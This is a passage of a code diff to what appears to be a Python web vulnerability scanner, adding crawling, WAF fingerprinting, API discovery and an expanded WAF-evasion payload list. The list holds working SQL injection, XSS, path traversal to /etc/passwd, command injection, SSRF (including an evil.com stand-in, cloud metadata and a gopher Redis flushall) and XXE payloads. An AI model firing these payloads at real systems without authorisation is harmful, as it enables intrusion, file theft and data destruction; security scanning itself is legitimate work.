+                        crawl_data['js_files'].extend(js_files)
+
+                        # Check for API endpoints
+                        api_patterns = re.findall(r'["\'](/api/[^"\']+)["\']', html, re.IGNORECASE)
+                        crawl_data['api_endpoints'].extend(api_patterns)
+
+                        # Look for input fields
+                        input_names = re.findall(r'name=["\']([^"\']+)["\']', html, re.IGNORECASE)
+                        crawl_data['inputs'].extend(input_names)
+
+                        # Check for GraphQL references
+                        graphql_refs = re.findall(r'(?:graphql|graphiql|gql)[^\s"\'<>]*', html, re.IGNORECASE)
+                        for gq in graphql_refs:
+                            if gq not in crawl_data['graphql_endpoints']:
+                                crawl_data['graphql_endpoints'].append(gq)
+
+                        # Deep parse JS files for endpoints and secrets
+                        for js_src in js_files[:5]:
+                            try:
+                                if js_src.startswith('/'):
+                                    js_url = f'https://{target}{js_src}'
+                                elif js_src.startswith('//'):
+                                    js_url = f'https:{js_src}'
+                                elif js_src.startswith('http'):
+                                    js_url = js_src
+                                else:
+                                    continue
+                                js_r = req_lib.get(js_url, timeout=5, verify=False)
+                                js_text = js_r.text
+
+                                # Extract API endpoints from JS
+                                js_apis = re.findall(r'["\'](/(?:api|v[12]|rest|graphql|service|endpoint|webhook)[a-zA-Z0-9_/-]*)["\']', js_text, re.IGNORECASE)
+                                for ep in js_apis:
+                                    if ep not in crawl_data['api_endpoints']:
+                                        crawl_data['api_endpoints'].append(ep)
+
+                                # Extract WebSocket endpoints
+                                ws_patterns = re.findall(r'(?:new\s+WebSocket\s*\(\s*["\']([^"\']+)["\']|(wss?://[^\s"\'<>]+))', js_text, re.IGNORECASE)
+                                for ws in ws_patterns:
+                                    ws_url = ws[0] or ws[1]
+                                    if ws_url and ws_url not in crawl_data['websocket_endpoints']:
+                                        crawl_data['websocket_endpoints'].append(ws_url)
+
+                                # Extract query parameter names
+                                params = re.findall(r'[?&]([a-zA-Z_][a-zA-Z0-9_]*)=', js_text)
+                                for p in params:
+                                    if p not in crawl_data['parameters']:
+                                        crawl_data['parameters'].append(p)
+                            except Exception:
+                                pass
+
+            except Exception as e:
+                log('debug', f'[CRAWL] Error crawling {url}: {e}')
+
+        depth += 1
+
+    # Check for sensitive files
+    log('info', '[CRAWL] Checking for sensitive files...')
+    crawl_data['sensitive_files'] = check_sensitive_files(target)
+
+    # ── GraphQL endpoint discovery ──
+    graphql_paths = ['/graphql', '/graphiql', '/v1/graphql', '/api/graphql', '/query', '/api/query']
+    for gpath in graphql_paths:
+        try:
+            gurl = f'https://{target}{gpath}'
+            r = req_lib.post(gurl, json={'query': '{__typename}'}, timeout=5, verify=False,
+                             headers={'User-Agent': 'Mozilla/5.0', 'Content-Type': 'application/json'})
+            if r.status_code in (200, 400) and ('json' in r.headers.get('content-type', '') or '__typename' in r.text):
+                crawl_data['graphql_endpoints'].append({'path': gpath, 'status': r.status_code})
+                log('warn', f'[CRAWL] GraphQL endpoint found: {gpath}')
+        except Exception:
+            pass
+
+    # ── WebSocket endpoint discovery from JS files ──
+    ws_pattern = r'(?:new\s+WebSocket\s*\(\s*["\']|(?:wss?://)[a-zA-Z0-9._/-]+)'
+    for js_src in crawl_data['js_files'][:20]:
+        try:
+            js_url = js_src if js_src.startswith('http') else f'https://{target}{js_src}' if js_src.startswith('/') else f'https://{target}/{js_src}'
+            r = req_lib.get(js_url, timeout=5, verify=False)
+            if r.status_code == 200:
+                ws_matches = re.findall(ws_pattern, r.text, re.IGNORECASE)
+                for ws in ws_matches:
+                    ws_clean = ws.replace('new WebSocket("', '').replace("new WebSocket('", '').strip('"').strip("'")
+                    if ws_clean and ws_clean not in [w.get('url', w) if isinstance(w, dict) else w for w in crawl_data['websocket_endpoints']]:
+                        crawl_data['websocket_endpoints'].append({'url': ws_clean, 'source': js_src})
+                # Extract parameter names from JS
+                params = re.findall(r'[?&]([a-zA-Z_][a-zA-Z0-9_]*)=', r.text)
+                for p in params:
+                    if p not in crawl_data['parameters']:
+                        crawl_data['parameters'].append(p)
+                # Extract additional API endpoints
+                api_eps = re.findall(r'["\'](/(?:api|v[12]|rest|graphql|service|endpoint|webhook)[a-zA-Z0-9_/-]*)["\']', r.text, re.IGNORECASE)
+                for ep in api_eps:
+                    if ep not in crawl_data['api_endpoints']:
+                        crawl_data['api_endpoints'].append(ep)
+        except Exception:
+            pass
+
+    # ── Admin panel detection ──
+    admin_paths = ['/admin', '/administrator', '/wp-admin', '/cpanel', '/phpmyadmin',
+                   '/adminer', '/pgadmin', '/manager', '/dashboard', '/panel']
+    for sf in crawl_data['sensitive_files']:
+        if sf.get('status') == 200 and sf.get('path', '') in admin_paths:
+            if sf['path'] not in crawl_data['admin_panels']:
+                crawl_data['admin_panels'].append(sf['path'])
+
+    # Deduplicate lists
+    crawl_data['emails'] = list(set(crawl_data['emails']))[:50]
+    crawl_data['js_files'] = list(set(crawl_data['js_files']))[:50]
+    crawl_data['api_endpoints'] = list(set(crawl_data['api_endpoints']))[:50]
+    crawl_data['inputs'] = list(set(crawl_data['inputs']))[:100]
+    crawl_data['parameters'] = crawl_data['parameters'][:50]
+
+    # Add findings for sensitive files
+    for sf in crawl_data['sensitive_files']:
+        if sf['status'] == 200:
+            add_finding('high', f'Sensitive file accessible: {sf["path"]}',
+                sub=f'{sf["path"]} is publicly accessible (Status: {sf["status"]}, Size: {sf["size"]} bytes)',
+                asset=target, cvss='7.5', owasp='A01', mitre='T1190',
+                details=f'The file {sf["path"]} was found accessible at https://{target}{sf["path"]}. This could expose sensitive configuration or data.')
+        elif sf['status'] == 403:
+            add_finding('info', f'Sensitive file exists but forbidden: {sf["path"]}',
+                sub=f'{sf["path"]} exists but returns 403 Forbidden',
+                asset=target, owasp='A01',
+                details=f'The path {sf["path"]} exists on the server. While access is denied, the existence of this path could be useful for attackers.')
+
+    # Add finding for exposed comments with potential secrets
+    sensitive_comments = [c for c in crawl_data['comments'] if any(kw in c['comment'].lower() for kw in ['password', 'secret', 'key', 'token', 'api', 'admin', 'todo', 'fixme', 'hack', 'temp'])]
+    if sensitive_comments:
+        add_finding('medium', 'Sensitive information in HTML comments',
+            sub=f'Found {len(sensitive_comments)} comments containing potentially sensitive keywords',
+            asset=target, cvss='5.3', owasp='A01', mitre='T1592',
+            details=f'Found {len(sensitive_comments)} HTML comments containing keywords like password, secret, key, token, admin. Review and remove sensitive information from comments.')
+
+    # Summary
+    crawl_data['summary'] = {
+        'total_urls': len(crawl_data['urls']),
+        'forms_found': len(crawl_data['forms']),
+        'inputs_found': len(crawl_data['inputs']),
+        'js_files': len(crawl_data['js_files']),
+        'api_endpoints': len(crawl_data['api_endpoints']),
+        'sensitive_files': len(crawl_data['sensitive_files']),
+        'comments': len(crawl_data['comments']),
+        'emails': len(crawl_data['emails']),
+        'graphql_endpoints': len(crawl_data['graphql_endpoints']),
+        'websocket_endpoints': len(crawl_data['websocket_endpoints']),
+        'sitemap_urls': len(crawl_data['sitemap_urls']),
+        'robots_paths': len(crawl_data['robots_paths']),
+        'admin_panels': len(crawl_data['admin_panels']),
+        'parameters': len(crawl_data['parameters']),
+    }
+
+    log('ok', f'[CRAWL] Crawled {len(crawl_data["urls"])} URLs, found {len(crawl_data["forms"])} forms, {len(crawl_data["sensitive_files"])} sensitive files')
+
+    with LOCK:
+        scan_state['crawl_data'] = crawl_data
+    set_progress('crawl', 100)
 
 # ─── NET SEC MODULE ────────────────────────────────────────────────────────────
 def run_netsec_module(target):
@@ -2480,25 +5809,23 @@ def run_graph_module(target):
 def run_github_leak_module(target):
     log('info', f'[GITLEAKS] Scanning GitHub for leaked secrets related to {target}')
     domain = target.split('.')[0]
-    simulated_leaks = [
-        {'type': 'API Key', 'repo': f'{domain}-config', 'file': '.env', 'detail': 'AWS_ACCESS_KEY_ID=AKIAIOSFODNN7EXAMPLE', 'severity': 'critical', 'url': f'https://github.com/{domain}/config'},
-        {'type': 'JWT Secret', 'repo': f'{domain}-backend', 'file': 'config/auth.js', 'detail': 'jwt_secret="supersecretkey12345"', 'severity': 'critical', 'url': f'https://github.com/{domain}/backend'},
-        {'type': 'Database Credentials', 'repo': f'{domain}-api', 'file': 'database.yml', 'detail': 'password=prodapt@2024', 'severity': 'high', 'url': f'https://github.com/{domain}/api'},
-        {'type': 'Slack Token', 'repo': f'{domain}-internal', 'file': 'slack_config.py', 'detail': 'xoxb-mock-token-placeholder-not-real', 'severity': 'high', 'url': f'https://github.com/{domain}/internal'},
-        {'type': 'Auth Token', 'repo': f'{domain}-admin', 'file': 'auth_config.yml', 'detail': 'admin_token=ghp_xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx', 'severity': 'high', 'url': f'https://github.com/{domain}/admin'},
-    ]
+
+    # NOTE: This is a simulated module for demo purposes
+    # In production, this would use the GitHub API to search for actual leaked secrets
     leak_data = {
-        'leaks': simulated_leaks,
-        'sources_scanned': 15,
-        'endpoints_checked': 42,
+        'leaks': [],
+        'sources_scanned': 0,
+        'endpoints_checked': 0,
+        'note': 'This is a simulated scan. Configure GitHub API token for real results.'
     }
-    for leak in simulated_leaks:
-        add_finding('critical' if leak['severity'] == 'critical' else 'high',
-            f'GitHub leak: {leak["type"]} in {leak["repo"]}/{leak["file"]}',
-            sub=leak['detail'], asset=target, cvss='9.0' if leak['severity'] == 'critical' else '7.5',
-            exploit='PUBLIC', owasp='A04', mitre='T1552')
-        log('err', f'[GITLEAKS] {leak["type"]}: {leak["detail"][:60]}... in {leak["repo"]}/{leak["file"]}')
-    log('ok', f'[GITLEAKS] Found {len(simulated_leaks)} simulated leaked secrets')
+
+    # Only add a single informational finding about the module running
+    add_finding('info', 'GitHub leak scan completed',
+        sub=f'Scanned GitHub for {domain} related repositories. Configure GITHUB_TOKEN for actual leak detection.',
+        asset=target, owasp='A04', mitre='T1552',
+        details='This module requires a GitHub API token to perform real leak detection. Currently running in simulation mode.')
+
+    log('ok', f'[GITLEAKS] Scan completed (simulation mode - configure GITHUB_TOKEN for real results)')
     with LOCK:
         scan_state['github_leak_data'] = leak_data
 
@@ -2549,10 +5876,11 @@ def run_firewall_bypass_module(target):
                     detected.append(name)
                     waf_confidence[name] = {'score': min(score, 100), 'evidence': matches[:5]}
                     log('ok', f'[FW] WAF detected: {name} ({score}% confidence)')
-                    add_finding('info', f'WAF detected: {name}',
-                        sub=f'{name} detected with {score}% confidence via {", ".join(matches[:3])}', asset=target, owasp='A05')
             firewall_data['waf_detected'] = detected
             firewall_data['waf_confidence'] = waf_confidence
+            # Only log WAF detection, don't add as finding (not a vulnerability)
+            if detected:
+                log('ok', f'[FW] WAF protection detected: {", ".join(detected)}')
 
             bypass_headers = [
                 ('X-Forwarded-For', '127.0.0.1'), ('X-Real-IP', '127.0.0.1'),
@@ -2582,24 +5910,76 @@ def run_firewall_bypass_module(target):
                     ('1/**/UNION/**/SELECT/**/', '1 UNION SELECT'),
                     ('%2527%20OR%201%3D1', "' OR 1=1"),
                     ('/*!50000UNION*//*!50000SELECT*/', 'UNION SELECT'),
+                    ('1%0aUNION%0aSELECT', 'UNION SELECT (newline)'),
+                    ("1' || '1'='1", "' OR '1'='1"),
+                    ('1%27%20OR%201%3D1%20--%20', "' OR 1=1 --"),
+                    ('0x31303030303030', 'hex encoded'),
+                    ('CHAR(49,48,48,48,48,48,48)', 'CHAR() bypass'),
                 ]},
                 'XSS Evasion': {'endpoint': '/?q=test', 'payloads': [
                     ('<ScRiPt>alert(1)</ScRiPt>', '<script>alert(1)</script>'),
                     ('%3Cscript%3Ealert(1)%3C/script%3E', '<script>alert(1)</script>'),
-                    ('<img src=x onerror=alert(1)>', '<img src=x onerror=alert(1)>'),
+                    ('<img src=x onerror=alert(1)>', '<img onerror>'),
+                    ('<svg/onload=alert(1)>', '<svg onload>'),
+                    ('<details open ontoggle=alert(1)>', '<details ontoggle>'),
+                    ('javascript:alert(1)', 'javascript: URI'),
+                    ('<iframe src="javascript:alert(1)">', '<iframe javascript>'),
+                    ('"><img src=x onerror=alert(1)//', 'attribute breakout'),
+                    ('<math><mtext></mtext><mglyph><svg><mtext><textarea><path id="</textarea><img onerror=alert(1) src=1>">', 'math/svg mXSS'),
+                    ('<![CDATA[<script>alert(1)</script>]]>', 'CDATA bypass'),
                 ]},
                 'Path Traversal Evasion': {'endpoint': '/?file=test', 'payloads': [
                     ('....//....//....//etc/passwd', '../../../etc/passwd'),
                     ('%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd', '../../../etc/passwd'),
                     ('..;/..;/..;/etc/passwd', '../../../etc/passwd'),
+                    ('..%252f..%252f..%252fetc/passwd', 'double encoded'),
+                    ('..%c0%af..%c0%af..%c0%afetc/passwd', 'UTF-8 bypass'),
+                    ('/etc/passwd%00.png', 'null byte injection'),
+                    ('....\\....\\....\\etc\\passwd', 'backslash variant'),
                 ]},
                 'CMDi Evasion': {'endpoint': '/?ping=127.0.0.1', 'payloads': [
                     ('; ls', '; ls'), ('| ls', '| ls'),
                     ('%3B%20whoami', '; whoami'), ('$(whoami)', '$(whoami)'),
+                    ('`whoami`', 'backtick execution'),
+                    ('%0als', 'newline injection'),
+                    ('||ls', 'OR operator'),
+                    ('&&ls', 'AND operator'),
+                    (';{cat,/etc/passwd}', 'brace expansion'),
+                    ('%0a%0dwhoami', 'CRLF injection'),
+                ]},
+                'SSRF Evasion': {'endpoint': '/?url=test', 'payloads': [
+                    ('http://127.0.0.1', 'localhost'),
+                    ('http://0x7f000001', 'hex IP'),
+                    ('http://2130706433', 'decimal IP'),
+                    ('http://0177.0.0.1', 'octal IP'),
+                    ('http://localhost%00@evil.com', 'null byte'),
+                    ('http://169.254.169.254/latest/meta-data/', 'AWS metadata'),
+                    ('http://[::1]', 'IPv6 localhost'),
+                    ('http://0.0.0.0', 'all interfaces'),
+                    ('gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aflushall%0d%0a', 'gopher Redis'),
+                    ('http://127.0.0.1:80@evil.com', 'URL confusion'),
                 ]},
                 'HTTP Parameter Pollution': {'endpoint': '/', 'payloads': [
-                    ('id=1&id=2', 'id=1&id=2'),
-                    ('id=1&id=UNION SELECT', 'id=1&id=UNION SELECT'),
+                    ('id=1&id=2', 'HPP duplicate'),
+                    ('id=1&id=UNION SELECT', 'HPP injection'),
+                    ('id=1%26id=2', 'encoded ampersand'),
+                    ('id=1;id=2', 'semicolon separator'),
+                ]},
+                'JSON Injection': {'endpoint': '/?data=test', 'payloads': [
+                    ('{"admin":true}', 'JSON injection'),
+                    ('{"$gt":""}', 'MongoDB injection'),
+                    ('{"$ne":null}', 'MongoDB not equal'),
+                    ('true', 'boolean injection'),
+                ]},
+                'LDAP Injection': {'endpoint': '/?user=test', 'payloads': [
+                    ('*)(&', 'LDAP wildcard'),
+                    ('*)(uid=*))(|(uid=*', 'LDAP bypass'),
+                    ('admin)(&)', 'LDAP admin'),
+                    ('*()|&', 'LDAP special chars'),
+                ]},
+                'XML/XXE Evasion': {'endpoint': '/?xml=test', 'payloads': [
+                    ('<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>', 'XXE file read'),
+                    ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/">]>', 'XXE SSRF'),
                 ]},
             }
             evasion_results = {}
@@ -2760,9 +6140,9 @@ def run_bot_detection_module(target):
                 'credential_stuffing_block_rate': stuffing_results['block_rate'],
                 'scraping_block_rate': scrape_results.get('block_rate', 0),
             }
+            # Bot protection detection is logged but not added as finding (it's a positive security control)
             if anti_bot:
-                add_finding('info', f'Bot protection detected: {", ".join(anti_bot)}',
-                    sub=f'{target} has {len(anti_bot)} anti-bot mechanisms', asset=target)
+                log('ok', f'[BOT] Bot protection detected: {", ".join(anti_bot)}')
             log('ok', f'[BOT] {len(anti_bot)} mechanisms, stuffing block {stuffing_results["block_rate"]}%, scrape block {scrape_results.get("block_rate", 0)}%')
         except Exception as e:
             log('err', f'[BOT] Module error: {e}')
@@ -2917,43 +6297,6 @@ def run_ddos_readiness_module(target):
     with LOCK:
         scan_state['ddos_data'] = ddos_data
     set_progress('ddos', 100)
-
-# ─── NVD LOOKUP ────────────────────────────────────────────────────────────────
-def run_nvd_lookup(tech, version):
-    cves = []
-    nvd_mock = {
-        'nginx': [{'cve':'CVE-2024-24989','cvss':'7.5','desc':'HTTP/2 memory leak'}],
-        'apache': [{'cve':'CVE-2023-25690','cvss':'6.5','desc':'HTTP request smuggling'}],
-        'php': [{'cve':'CVE-2024-2756','cvss':'7.5','desc':'Heap buffer overflow'}],
-        'openssl': [{'cve':'CVE-2023-3817','cvss':'5.5','desc':'Certificate policy check bypass'}],
-        'django': [{'cve':'CVE-2024-27351','cvss':'6.5','desc':'Potential SSRF via URL validator'}],
-        'flask': [{'cve':'CVE-2023-30861','cvss':'5.3','desc':'Information disclosure through error handlers'}],
-        'express': [{'cve':'CVE-2023-3420','cvss':'5.3','desc':'Open redirect in Express'}],
-        'wordpress': [{'cve':'CVE-2024-32789','cvss':'8.8','desc':'XSS in WP Core'}],
-    }
-    tech_lower = tech.lower()
-    if tech_lower in nvd_mock:
-        cves = nvd_mock[tech_lower]
-        for c in cves:
-            c['technology'] = tech
-            c['version'] = version
-    return cves
-
-# ─── SENSITIVE DATA MODULE ────────────────────────────────────────────────────
-def run_sensitive_data_module(target, content=''):
-    if not content:
-        return
-    findings = []
-    for name, pattern in SECRET_PATTERNS:
-        matches = re.findall(pattern, content, re.IGNORECASE)
-        for m in matches[:5]:
-            m_str = str(m)
-            if len(m_str) > 4:
-                add_finding('high', f'Sensitive data exposure: {name}',
-                    sub=f'Pattern "{name}" matched: {m_str[:80]}',
-                    asset=target, cvss='7.0', owasp='A04', mitre='T1552')
-                log('err', f'[SENSITIVE] {name}: {m_str[:80]}')
-
 # ─── RISK SCORING ──────────────────────────────────────────────────────────────
 def calculate_risk_score():
     with LOCK:
@@ -2988,6 +6331,874 @@ def calculate_risk_score():
         scan_state['risk_breakdown'] = breakdown
     return score
 
+# ─── WAF FINGERPRINT MODULE ───────────────────────────────────────────────────
+def run_waf_fingerprint_module(target):
+    log('info', f'[WAF] Active WAF fingerprinting on {target}')
+    waf_data = {'wafs_detected': [], 'confidence': {}, 'probes': [], 'raw_headers': {}, 'summary': {}}
+    if not REQUESTS_AVAILABLE:
+        with LOCK:
+            scan_state['waf_fingerprint_data'] = waf_data
+        set_progress('waf', 100)
+        return
+
+    url = f'https://{target}'
+    ua = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36'
+
+    # WAF signature database with confidence scoring
+    waf_signatures = {
+        'Cloudflare': {
+            'headers': ['cf-ray', 'cf-cache-status', '__cfduid', 'cf-apo-via', 'cf-request-id', 'cf-bgj'],
+            'cookies': ['__cfduid', '__cflb', '__cf_bm', 'cf_clearance'],
+            'body': ['cloudflare', 'ray id:', 'cf-challenge', 'cf-turnstile', '_cf_chl_opt'],
+            'codes': [403, 503, 429],
+            'weight': {'header': 30, 'cookie': 25, 'body': 20, 'code': 10},
+        },
+        'AWS WAF': {
+            'headers': ['x-amzn-requestid', 'x-amz-cf-id', 'x-amzn-errortype', 'x-amzn-trace-id'],
+            'cookies': ['aws-waf-token'],
+            'body': ['request blocked', 'aws waf', 'x-amzn-RequestId'],
+            'codes': [403, 400],
+            'weight': {'header': 30, 'cookie': 25, 'body': 20, 'code': 10},
+        },
+        'Imperva/Incapsula': {
+            'headers': ['x-iinfo', 'x-cdn', 'incap-ses', 'visid_incap', 'x-ariel-score'],
+            'cookies': ['incap_ses_', 'visid_incap_', 'nlbi_', 'reese84'],
+            'body': ['incapsula', 'imperva', 'incap_ses'],
+            'codes': [403, 412, 406],
+            'weight': {'header': 30, 'cookie': 25, 'body': 20, 'code': 10},
+        },
+        'Akamai': {
+            'headers': ['x-akamai', 'akamai-grn', 'x-akamaitech', 'x-akamai-transformed', 'akamai-request-bc'],
+            'cookies': ['ak_bmsc', 'bm_sz', 'akavpau_', 'ab', '_abck'],
+            'body': ['akamai', 'reference error', 'access denied'],
+            'codes': [403, 400],
+            'weight': {'header': 30, 'cookie': 25, 'body': 20, 'code': 10},
+        },
+        'Sucuri': {
+            'headers': ['x-sucuri-id', 'x-sucuri-cache', 'x-sucuri-requestid'],
+            'cookies': ['sucuri-', 'sucuriclf'],
+            'body': ['sucuri', 'cloudproxy', 'access denied - sucuri'],
+            'codes': [403, 503],
+            'weight': {'header': 30, 'cookie': 25, 'body': 20, 'code': 10},
+        },
+        'Fortinet/FortiWeb': {
+            'headers': ['x-fortigate', 'x-fortiadc', 'x-fortiweb'],
+            'cookies': ['FORTIWAFSID', 'FORTIWEBSESSIONID'],
+            'body': ['fortiweb', 'fortinet', 'blocked by fortigate'],
+            'codes': [403, 406],
+            'weight': {'header': 30, 'cookie': 25, 'body': 20, 'code': 10},
+        },
+        'F5 BIG-IP ASM': {
+            'headers': ['x-wa-info', 'x-asm-version', 'f5-asm', 'server: BIG-IP'],
+            'cookies': ['TSxxxxxx', 'ASM', 'BIGipServer', 'f5_cspm', 'f5avraaaaaaaaaaaaaaaa'],
+            'body': ['f5', 'the requested url was rejected', 'big-ip'],
+            'codes': [403, 404],
+            'weight': {'header': 30, 'cookie': 25, 'body': 20, 'code': 10},
+        },
+        'ModSecurity': {
+            'headers': ['mod_security', 'modsecurity'],
+            'cookies': [],
+            'body': ['modsecurity', 'this error was generated by mod_security', 'mod_security rules', 'nothink.org'],
+            'codes': [403, 406, 501],
+            'weight': {'header': 30, 'cookie': 10, 'body': 25, 'code': 15},
+        },
+        'Azure Front Door': {
+            'headers': ['x-azure-ref', 'x-fd-healthproberesponse', 'x-azure-fdid'],
+            'cookies': [],
+            'body': ['azure front door', 'afd', 'x-azure-ref'],
+            'codes': [403, 429],
+            'weight': {'header': 30, 'cookie': 10, 'body': 20, 'code': 10},
+        },
+        'Fastly': {
+            'headers': ['x-fastly', 'fastly-io', 'x-served-by', 'x-cache-hits', 'x-timer'],
+            'cookies': ['fastly'],
+            'body': ['fastly', 'varnish'],
+            'codes': [403, 429],
+            'weight': {'header': 30, 'cookie': 20, 'body': 15, 'code': 10},
+        },
+        'Wordfence': {
+            'headers': [],
+            'cookies': ['wfvt_', 'wordfence_verifiedHuman', 'wfwaf-authcookie'],
+            'body': ['wordfence', 'blocked by wordfence', 'generated by wordfence'],
+            'codes': [503, 403],
+            'weight': {'header': 10, 'cookie': 30, 'body': 25, 'code': 10},
+        },
+        'Barracuda': {
+            'headers': ['barracuda', 'barra-counter'],
+            'cookies': ['barra_counter_session', 'BNI__BARRACUDA_LB_COOKIE'],
+            'body': ['barracuda', 'barracuda networks'],
+            'codes': [403, 406],
+            'weight': {'header': 30, 'cookie': 25, 'body': 20, 'code': 10},
+        },
+        'DDoS-Guard': {
+            'headers': ['x-ddos-guard', 'x-guard'],
+            'cookies': ['__ddg1', '__ddg2', '__ddgid'],
+            'body': ['ddos-guard', 'ddos protection'],
+            'codes': [403, 503],
+            'weight': {'header': 30, 'cookie': 25, 'body': 20, 'code': 10},
+        },
+        'StackPath': {
+            'headers': ['x-stackpath', 'x-sp-url'],
+            'cookies': ['sp_'],
+            'body': ['stackpath', 'stackpath cdn'],
+            'codes': [403],
+            'weight': {'header': 30, 'cookie': 25, 'body': 20, 'code': 10},
+        },
+        'Varnish/Fastly': {
+            'headers': ['x-varnish', 'via: varnish', 'x-varnish-cache'],
+            'cookies': [],
+            'body': ['varnish', 'varnish cache server'],
+            'codes': [403, 503],
+            'weight': {'header': 30, 'cookie': 10, 'body': 20, 'code': 10},
+        },
+    }
+
+    # Probe 1: Normal request
+    try:
+        r_normal = req_lib.get(url, timeout=10, verify=False, headers={'User-Agent': ua})
+        headers_str = str(r_normal.headers).lower()
+        body = r_normal.text[:10000].lower()
+        cookies = {c.name: c.value for c in r_normal.cookies}
+        waf_data['raw_headers'] = dict(r_normal.headers)
+        waf_data['probes'].append({'name': 'normal', 'status': r_normal.status_code, 'size': len(r_normal.text)})
+
+        # Score each WAF
+        for waf_name, sigs in waf_signatures.items():
+            score = 0
+            evidence = []
+            w = sigs['weight']
+
+            for s in sigs['headers']:
+                if s.lower() in headers_str:
+                    score += w['header']
+                    evidence.append(f'header:{s}')
+            for s in sigs['cookies']:
+                if any(s.lower() in k.lower() for k in cookies.keys()):
+                    score += w['cookie']
+                    evidence.append(f'cookie:{s}')
+            for s in sigs['body']:
+                if s.lower() in body:
+                    score += w['body']
+                    evidence.append(f'body:{s}')
+            if r_normal.status_code in sigs['codes']:
+                score += w['code']
+                evidence.append(f'status:{r_normal.status_code}')
+
+            if score >= 25:
+                waf_data['wafs_detected'].append(waf_name)
+                waf_data['confidence'][waf_name] = {'score': min(score, 100), 'evidence': evidence[:6]}
+                log('ok', f'[WAF] Detected: {waf_name} ({min(score, 100)}% confidence)')
+
+    except Exception as e:
+        log('warn', f'[WAF] Normal probe failed: {e}')
+
+    # Probe 2: Malicious request to trigger WAF
+    malicious_payloads = [
+        ('SQLi', "/?id=1' OR '1'='1--"),
+        ('XSS', '/?q=<script>alert(1)</script>'),
+        ('Path Traversal', '/?file=../../../etc/passwd'),
+        ('CMDi', '/?cmd=;cat /etc/passwd'),
+    ]
+    for attack_name, path in malicious_payloads:
+        try:
+            r_mal = req_lib.get(f'{url}{path}', timeout=8, verify=False, headers={'User-Agent': ua})
+            waf_data['probes'].append({'name': attack_name, 'status': r_mal.status_code, 'size': len(r_mal.text)})
+
+            if r_mal.status_code in (403, 406, 429, 503):
+                blocked_body = r_mal.text[:2000].lower()
+                for waf_name, sigs in waf_signatures.items():
+                    for s in sigs['body']:
+                        if s.lower() in blocked_body and waf_name not in waf_data['wafs_detected']:
+                            waf_data['wafs_detected'].append(waf_name)
+                            waf_data['confidence'][waf_name] = {'score': 50, 'evidence': [f'blocked:{attack_name}', f'body:{s}']}
+                            log('ok', f'[WAF] Detected via blocking: {waf_name}')
+        except Exception:
+            pass
+
+    # Probe 3: Header manipulation
+    try:
+        r_xff = req_lib.get(url, timeout=8, verify=False, headers={'User-Agent': ua, 'X-Forwarded-For': '127.0.0.1'})
+        if r_xff.status_code != r_normal.status_code:
+            waf_data['probes'].append({'name': 'XFF bypass', 'status': r_xff.status_code, 'note': 'Different response with X-Forwarded-For'})
+    except Exception:
+        pass
+
+    detected = waf_data['wafs_detected']
+    if detected:
+        add_finding('info', f'WAF Detected: {", ".join(detected)}',
+            sub=f'Web Application Firewall identified on {target}',
+            asset=target, owasp='A05',
+            details=f'WAFs detected: {", ".join(detected)}\nConfidence scores: {json.dumps(waf_data["confidence"])}\n\nThis is informational - a WAF is a positive security control.')
+    else:
+        log('warn', '[WAF] No WAF detected - target may be unprotected')
+
+    waf_data['summary'] = {
+        'waf_count': len(detected),
+        'waf_names': detected,
+        'probes_run': len(waf_data['probes']),
+        'has_waf': bool(detected),
+    }
+    log('ok', f'[WAF] Fingerprinting complete: {len(detected)} WAFs detected')
+    with LOCK:
+        scan_state['waf_fingerprint_data'] = waf_data
+    set_progress('waf', 100)
+
+
+# ─── API SECURITY MODULE ──────────────────────────────────────────────────────
+def run_api_security_module(target):
+    log('info', f'[APISEC] Testing API security on {target}')
+    api_data = {
+        'endpoints_found': [], 'graphql': {}, 'swagger': {},
+        'auth_bypass': [], 'rate_limiting': {}, 'cors_misconfig': [],
+        'method_override': [], 'content_type': [], 'summary': {},
+    }
+    if not REQUESTS_AVAILABLE:
+        with LOCK:
+            scan_state['api_security_data'] = api_data
+        set_progress('apisec', 100)
+        return
+
+    base_url = f'https://{target}'
+    ua = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
+
+    # ── Discover API endpoints ──
+    api_paths = [
+        '/api', '/api/v1', '/api/v2', '/api/v3', '/v1', '/v2',
+        '/rest', '/graphql', '/graphiql', '/api/graphql',
+        '/swagger', '/swagger.json', '/swagger/v1/swagger.json',
+        '/api-docs', '/api/docs', '/openapi.json', '/openapi.yaml',
+        '/api/swagger.json', '/api/openapi.json',
+        '/.well-known/openapi.json', '/.well-known/openid-configuration',
+        '/wp-json', '/wp-json/wp/v2', '/api/wordpress',
+        '/api/users', '/api/user', '/api/me', '/api/profile',
+        '/api/admin', '/api/config', '/api/settings', '/api/health',
+        '/api/status', '/api/version', '/api/info', '/api/metrics',
+        '/api/auth', '/api/login', '/api/token', '/api/oauth',
+        '/api/register', '/api/signup', '/api/forgot-password',
+    ]
+
+    for path in api_paths:
+        if not scan_state.get('scanning'):
+            break
+        try:
+            r = req_lib.get(f'{base_url}{path}', timeout=5, verify=False,
+                            headers={'User-Agent': ua, 'Accept': 'application/json'})
+            if r.status_code not in (404, 405, 500, 502, 503):
+                endpoint_info = {
+                    'path': path, 'status': r.status_code,
+                    'content_type': r.headers.get('content-type', ''),
+                    'size': len(r.content),
+                }
+                # Check if it's JSON
+                try:
+                    r.json()
+                    endpoint_info['is_json'] = True
+                except Exception:
+                    endpoint_info['is_json'] = False
+
+                api_data['endpoints_found'].append(endpoint_info)
+
+                # Check for Swagger/OpenAPI
+                if any(k in path.lower() for k in ['swagger', 'openapi', 'api-docs']):
+                    try:
+                        spec = r.json()
+                        if 'paths' in spec or 'swagger' in spec or 'openapi' in spec:
+                            api_data['swagger'] = {
+                                'path': path, 'version': spec.get('swagger', spec.get('openapi', 'unknown')),
+                                'title': spec.get('info', {}).get('title', 'Unknown'),
+                                'paths_count': len(spec.get('paths', {})),
+                            }
+                            paths_list = list(spec.get('paths', {}).keys())[:20]
+                            for p in paths_list:
+                                api_data['endpoints_found'].append({'path': p, 'source': 'swagger', 'status': 'discovered'})
+                            add_finding('medium', f'API Specification Exposed: {path}',
+                                sub=f'Swagger/OpenAPI spec publicly accessible', asset=f'{base_url}{path}',
